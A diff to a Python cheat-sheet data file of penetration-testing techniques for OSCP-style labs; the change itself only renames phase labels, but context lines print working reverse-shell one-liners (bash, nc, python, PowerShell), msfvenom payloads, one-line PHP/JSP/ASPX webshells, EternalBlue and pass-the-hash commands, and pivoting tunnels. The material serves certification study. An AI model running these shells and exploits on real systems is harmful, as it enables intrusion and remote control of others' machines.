@@ -17,14 +17,14 @@ PHASES = [
     "Recon",
     "Enumeration",
     "Web Exploitation",
-    "Finding & Modifying Exploits",
-    "Access & Shells",
+    "Finding and Modifying Exploits",
+    "Access and Shells",
     "File Transfers",
     "Password Attacks",
     "Linux Privesc",
     "Windows Privesc",
     "Active Directory",
-    "Pivoting & Tunneling",
+    "Pivoting and Tunneling",
 ]
 
 
@@ -292,7 +292,7 @@ TECHNIQUES += [
 # FINDING & MODIFYING EXPLOITS
 # ---------------------------------------------------------------------------
 TECHNIQUES += [
-    t("Finding & Modifying Exploits", "Search for a public exploit", ["searchsploit", "exploit-db", "cve", "exploits"],
+    t("Finding and Modifying Exploits", "Search for a public exploit", ["searchsploit", "exploit-db", "cve", "exploits"],
       'searchsploit "apache 2.4"\n'
       "searchsploit -m 50383\n"
       "searchsploit -p 50383",
@@ -301,7 +301,7 @@ TECHNIQUES += [
        ("-p <id>", "print the full path + URL")],
       "Map the exact service version (from -sV) to a known exploit. Copy it locally with -m so you can read and edit it before running - never run exploit code blind."),
 
-    t("Finding & Modifying Exploits", "Read before you run - edit the exploit", ["exploit", "modify", "rhost", "lhost", "shellcode"],
+    t("Finding and Modifying Exploits", "Read before you run - edit the exploit", ["exploit", "modify", "rhost", "lhost", "shellcode"],
       "# in the script, fix these before running:\n"
       "RHOST / target IP + port\n"
       "LHOST / LPORT  (your tun0 IP)\n"
@@ -311,7 +311,7 @@ TECHNIQUES += [
        ("hardcoded paths", "exploit authors leave /tmp, usernames, offsets baked in")],
       "Most Exploit-DB scripts don't work out of the box. Read the whole thing, understand what it does, then set the target, your listener, and the payload. This is explicitly an OSCP skill."),
 
-    t("Finding & Modifying Exploits", "Compile a C exploit (Linux + Windows)", ["gcc", "compile", "mingw", "exploit", "cross-compile"],
+    t("Finding and Modifying Exploits", "Compile a C exploit (Linux + Windows)", ["gcc", "compile", "mingw", "exploit", "cross-compile"],
       "gcc exploit.c -o exploit\n"
       "i686-w64-mingw32-gcc exploit.c -o exploit.exe -lws2_32",
       [("gcc", "compile for Linux"),
@@ -319,7 +319,7 @@ TECHNIQUES += [
        ("-lws2_32", "link the Windows sockets library (needed for network code)")],
       "Kernel and privesc exploits usually ship as C source. Compile Linux ones on a matching glibc if you can; cross-compile Windows ones with mingw so you never need a Windows box."),
 
-    t("Finding & Modifying Exploits", "Generate payloads with msfvenom", ["msfvenom", "payload", "reverse-shell", "exe", "elf", "aspx"],
+    t("Finding and Modifying Exploits", "Generate payloads with msfvenom", ["msfvenom", "payload", "reverse-shell", "exe", "elf", "aspx"],
       "msfvenom -p windows/x64/shell_reverse_tcp LHOST=10.10.14.x LPORT=443 -f exe -o s.exe\n"
       "msfvenom -p linux/x64/shell_reverse_tcp LHOST=10.10.14.x LPORT=443 -f elf -o s.elf\n"
       "msfvenom -p java/jsp_shell_reverse_tcp LHOST=10.10.14.x LPORT=443 -f war -o s.war",
@@ -335,7 +335,7 @@ TECHNIQUES += [
 # ACCESS & SHELLS
 # ---------------------------------------------------------------------------
 TECHNIQUES += [
-    t("Access & Shells", "Reverse shell one-liners (Linux)", ["reverse-shell", "bash", "nc", "python", "shell", "revshell"],
+    t("Access and Shells", "Reverse shell one-liners (Linux)", ["reverse-shell", "bash", "nc", "python", "shell", "revshell"],
       "bash -i >& /dev/tcp/10.10.14.x/443 0>&1\n"
       "rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc 10.10.14.x 443 >/tmp/f\n"
       "python3 -c 'import socket,os,pty;s=socket.socket();s.connect((\"10.10.14.x\",443));[os.dup2(s.fileno(),f) for f in(0,1,2)];pty.spawn(\"/bin/bash\")'",
@@ -346,7 +346,7 @@ TECHNIQUES += [
       "The bash /dev/tcp one is cleanest when bash exists. The mkfifo one works on /bin/sh. The python one lands you a PTY immediately. Keep revshells.com in mind for other languages.",
       "URL-encode the payload when sending it through a web parameter, or the &, ; and spaces will break it."),
 
-    t("Access & Shells", "Reverse shell one-liners (Windows)", ["reverse-shell", "powershell", "windows", "shell", "revshell"],
+    t("Access and Shells", "Reverse shell one-liners (Windows)", ["reverse-shell", "powershell", "windows", "shell", "revshell"],
       "powershell -nop -c \"$c=New-Object System.Net.Sockets.TCPClient('10.10.14.x',443);$s=$c.GetStream();[byte[]]$b=0..65535|%{0};while(($i=$s.Read($b,0,$b.Length)) -ne 0){$d=(New-Object Text.ASCIIEncoding).GetString($b,0,$i);$r=(iex $d 2>&1|Out-String);$sb=([Text.Encoding]::ASCII).GetBytes($r);$s.Write($sb,0,$sb.Length);$s.Flush()}\"",
       [("-nop", "no profile - skip any startup script that might interfere"),
        ("-c", "run this command string"),
@@ -355,7 +355,7 @@ TECHNIQUES += [
       "The reliable PowerShell reverse shell. Base64-encode it (-enc) when quoting through another command is painful. Pairs with a plain nc listener.",
       "Encode with: [Convert]::ToBase64String([Text.Encoding]::Unicode.GetBytes($cmd)) then run powershell -enc <b64>."),
 
-    t("Access & Shells", "Catch the shell (listeners)", ["listener", "nc", "netcat", "rlwrap", "pwncat", "handler"],
+    t("Access and Shells", "Catch the shell (listeners)", ["listener", "nc", "netcat", "rlwrap", "pwncat", "handler"],
       "nc -lvnp 443\n"
       "rlwrap nc -lvnp 443\n"
       "pwncat-cs -lp 443",
@@ -364,7 +364,7 @@ TECHNIQUES += [
        ("pwncat-cs", "auto-stabilises the TTY and adds up/download helpers")],
       "443/80 are the ports egress filters usually allow out. rlwrap makes a raw shell bearable; pwncat does the TTY upgrade for you."),
 
-    t("Access & Shells", "Stabilise a dumb shell (full TTY upgrade)", ["tty", "pty", "shell-upgrade", "stty", "socat", "interactive"],
+    t("Access and Shells", "Stabilise a dumb shell (full TTY upgrade)", ["tty", "pty", "shell-upgrade", "stty", "socat", "interactive"],
       "python3 -c 'import pty;pty.spawn(\"/bin/bash\")'\n"
       "# Ctrl+Z\n"
       "stty raw -echo; fg\n"
@@ -379,7 +379,7 @@ TECHNIQUES += [
       "A raw nc shell has no job control, no tab-complete, and Ctrl-C kills it. This five-step dance turns it into a proper terminal. The single most-used post-foothold technique.",
       "No python? Use: script -qc /bin/bash /dev/null  as step 1. Best of all is a full socat TTY if socat is on both ends."),
 
-    t("Access & Shells", "socat full TTY shell", ["socat", "tty", "reverse-shell", "shell-upgrade", "stable"],
+    t("Access and Shells", "socat full TTY shell", ["socat", "tty", "reverse-shell", "shell-upgrade", "stable"],
       "# listener (you):\n"
       "socat file:`tty`,raw,echo=0 tcp-listen:443\n"
       "# target:\n"
@@ -676,7 +676,7 @@ TECHNIQUES += [
 # PIVOTING & TUNNELING
 # ---------------------------------------------------------------------------
 TECHNIQUES += [
-    t("Pivoting & Tunneling", "SSH port forwarding (L / R / D)", ["ssh", "port-forward", "pivoting", "tunnel", "proxychains"],
+    t("Pivoting and Tunneling", "SSH port forwarding (L / R / D)", ["ssh", "port-forward", "pivoting", "tunnel", "proxychains"],
       "ssh -L 8080:127.0.0.1:80 user@$IP     # local: reach target's internal :80 at your :8080\n"
       "ssh -R 9001:127.0.0.1:9001 user@$IP   # remote: expose YOUR service to the target\n"
       "ssh -D 1080 user@$IP                  # dynamic: a SOCKS proxy over SSH",
@@ -685,7 +685,7 @@ TECHNIQUES += [
        ("-D 1080", "SOCKS proxy - send any tool through the pivot via proxychains")],
       "When a foothold can reach a second network you can't, SSH tunnels bridge it with zero extra tooling. -D + proxychains is the most flexible: run nmap/ffuf against the inner net."),
 
-    t("Pivoting & Tunneling", "proxychains + SOCKS", ["proxychains", "socks", "pivoting", "tunnel", "nmap"],
+    t("Pivoting and Tunneling", "proxychains + SOCKS", ["proxychains", "socks", "pivoting", "tunnel", "nmap"],
       "# /etc/proxychains4.conf  ->  socks5 127.0.0.1 1080\n"
       "proxychains -q nmap -sT -Pn -p 445,3389 172.16.0.5\n"
       "proxychains -q evil-winrm -i 172.16.0.5 -u user -p pass",
@@ -694,7 +694,7 @@ TECHNIQUES += [
        ("-q", "quiet proxychains' per-connection chatter")],
       "The glue that sends ordinary tools through a pivot. Remember: only full TCP-connect works through SOCKS, so no -sS, no UDP, and no ICMP host discovery."),
 
-    t("Pivoting & Tunneling", "chisel reverse SOCKS", ["chisel", "pivoting", "socks", "tunnel", "reverse"],
+    t("Pivoting and Tunneling", "chisel reverse SOCKS", ["chisel", "pivoting", "socks", "tunnel", "reverse"],
       "# you (server):\n"
       "./chisel server -p 8000 --reverse\n"
       "# target (client):\n"
@@ -704,7 +704,7 @@ TECHNIQUES += [
        ("reverse", "the target connects to YOU - survives inbound firewalls")],
       "When you can't SSH into the pivot (Windows, no creds), chisel builds the SOCKS tunnel over a single outbound HTTP connection. Pair with proxychains exactly like SSH -D."),
 
-    t("Pivoting & Tunneling", "ligolo-ng (tun-based pivot)", ["ligolo", "pivoting", "tunnel", "tun", "socks"],
+    t("Pivoting and Tunneling", "ligolo-ng (tun-based pivot)", ["ligolo", "pivoting", "tunnel", "tun", "socks"],
       "# you:\n"
       "sudo ip tuntap add user $USER mode tun ligolo; sudo ip link set ligolo up\n"
       "./proxy -selfcert\n"
@@ -715,7 +715,7 @@ TECHNIQUES += [
        ("agent -connect", "the target connects back; add its subnet as a route")],
       "The modern favourite: no proxychains, no SOCKS quirks. After adding a route to the target's subnet, every tool reaches the inner network natively - nmap -sS and all."),
 
-    t("Pivoting & Tunneling", "Windows netsh port forward", ["netsh", "port-forward", "windows", "pivoting", "portproxy"],
+    t("Pivoting and Tunneling", "Windows netsh port forward", ["netsh", "port-forward", "windows", "pivoting", "portproxy"],
       "netsh interface portproxy add v4tov4 listenport=3389 listenaddress=0.0.0.0 connectport=3389 connectaddress=172.16.0.5",
       [("portproxy add v4tov4", "forward an IPv4 port to another IPv4 host"),
        ("listenport/listenaddress", "what to open on the compromised Windows box"),
@@ -737,7 +737,7 @@ TECHNIQUES += [
        ("EXEC xp_cmdshell 'cmd'", "run OS commands as the SQL service account")],
       "MSSQL service accounts usually hold SeImpersonate, so xp_cmdshell RCE feeds straight into a Potato to SYSTEM. Also try 'enable_xp_cmdshell' in nxc's mssql module."),
 
-    t("Access & Shells", "WinRM shell with evil-winrm", ["evil-winrm", "winrm", "windows", "shell", "5985", "lateral-movement"],
+    t("Access and Shells", "WinRM shell with evil-winrm", ["evil-winrm", "winrm", "windows", "shell", "5985", "lateral-movement"],
       "evil-winrm -i $IP -u user -p pass\n"
       "evil-winrm -i $IP -u user -H <NTLM>\n"
       "*Evil-WinRM* PS> upload linpeas.exe   ;   download loot.txt",
@@ -746,7 +746,7 @@ TECHNIQUES += [
        ("upload / download", "built-in file transfer over the WinRM channel")],
       "The clean way onto a Windows box when the user is in Remote Management Users (port 5985). Full PowerShell with upload/download baked in - no shell-stabilising needed."),
 
-    t("Access & Shells", "RDP from Kali with xfreerdp", ["rdp", "xfreerdp", "windows", "3389", "pass-the-hash", "gui"],
+    t("Access and Shells", "RDP from Kali with xfreerdp", ["rdp", "xfreerdp", "windows", "3389", "pass-the-hash", "gui"],
       "xfreerdp /u:user /p:pass /v:$IP /dynamic-resolution +clipboard /drive:share,.\n"
       "xfreerdp /u:Administrator /pth:<NTLM> /v:$IP",
       [("/u /p /v", "user / password / target"),
@@ -883,7 +883,7 @@ TECHNIQUES += [
 
 # --- named CVE chains -------------------------------------------------------
 TECHNIQUES += [
-    t("Access & Shells", "EternalBlue (MS17-010)", ["eternalblue", "ms17-010", "smb", "windows", "rce", "cve"],
+    t("Access and Shells", "EternalBlue (MS17-010)", ["eternalblue", "ms17-010", "smb", "windows", "rce", "cve"],
       "nmap -p445 --script smb-vuln-ms17-010 $IP\n"
       "# manual (no Metasploit): AutoBlue-MS17-010\n"
       "python3 eternalblue_exploit7.py $IP shellcode/sc_x64.bin",
@@ -1055,7 +1055,7 @@ TECHNIQUES += [
 
 # --- more Pivoting ----------------------------------------------------------
 TECHNIQUES += [
-    t("Pivoting & Tunneling", "sshuttle (transparent subnet VPN)", ["sshuttle", "pivoting", "ssh", "tunnel", "subnet"],
+    t("Pivoting and Tunneling", "sshuttle (transparent subnet VPN)", ["sshuttle", "pivoting", "ssh", "tunnel", "subnet"],
       "sshuttle -r user@$IP 172.16.0.0/24\n"
       "sshuttle -r user@$IP 172.16.0.0/24 --dns",
       [("-r user@$IP", "the SSH pivot you have creds on"),
@@ -1063,14 +1063,14 @@ TECHNIQUES += [
        ("--dns", "also tunnel DNS lookups")],
       "The least fiddly pivot when you have SSH on the foothold: it transparently routes a whole subnet over SSH, so every local tool reaches the inner network natively - no proxychains, no SOCKS caveats."),
 
-    t("Pivoting & Tunneling", "plink reverse forward (Windows)", ["plink", "putty", "windows", "pivoting", "port-forward"],
+    t("Pivoting and Tunneling", "plink reverse forward (Windows)", ["plink", "putty", "windows", "pivoting", "port-forward"],
       "plink.exe -ssh -R 3389:127.0.0.1:3389 user@10.10.14.x -pw pass",
       [("plink.exe", "PuTTY's command-line SSH client - drop it on the Windows pivot"),
        ("-R 3389:127.0.0.1:3389", "expose the pivot's RDP back to your Kali"),
        ("-pw", "password inline (it's a throwaway box)")],
       "A pre-chisel way to pivot from a Windows host that has no OpenSSH: plink dials back to an SSH server on your Kali and reverse-forwards an internal port to you."),
 
-    t("Pivoting & Tunneling", "socat single-port relay", ["socat", "pivoting", "port-forward", "relay"],
+    t("Pivoting and Tunneling", "socat single-port relay", ["socat", "pivoting", "port-forward", "relay"],
       "# on the compromised pivot:\n"
       "socat TCP-LISTEN:8080,fork,reuseaddr TCP:172.16.0.5:80",
       [("TCP-LISTEN:8080", "open a port on the pivot"),
@@ -1081,7 +1081,7 @@ TECHNIQUES += [
 
 # --- webshells --------------------------------------------------------------
 TECHNIQUES += [
-    t("Access & Shells", "One-line webshells", ["webshell", "php", "jsp", "aspx", "rce", "upload"],
+    t("Access and Shells", "One-line webshells", ["webshell", "php", "jsp", "aspx", "rce", "upload"],
       "php:  <?php system($_GET['c']); ?>\n"
       "jsp:  <% Runtime.getRuntime().exec(request.getParameter(\"c\")); %>\n"
       "aspx: <% Response.Write(new ActiveXObject(\"WScript.Shell\").Exec(Request[\"c\"]).StdOut.ReadAll()); %>",
@@ -1227,7 +1227,7 @@ nxc smb targets.txt -u user -H <NTLM> --shares""",
 
 # --- buffer overflow (PEN-200 workflow) -------------------------------------
 TECHNIQUES += [
-    t("Finding & Modifying Exploits", "Windows stack buffer overflow (PEN-200 workflow)", ["buffer-overflow", "bof", "eip", "mona", "msfvenom", "exploit-dev"],
+    t("Finding and Modifying Exploits", "Windows stack buffer overflow (PEN-200 workflow)", ["buffer-overflow", "bof", "eip", "mona", "msfvenom", "exploit-dev"],
       r"""# 1) fuzz until the service crashes, 2) find the offset to EIP:
 msf-pattern_create -l 3000
 msf-pattern_offset -l 3000 -q <EIP_value>
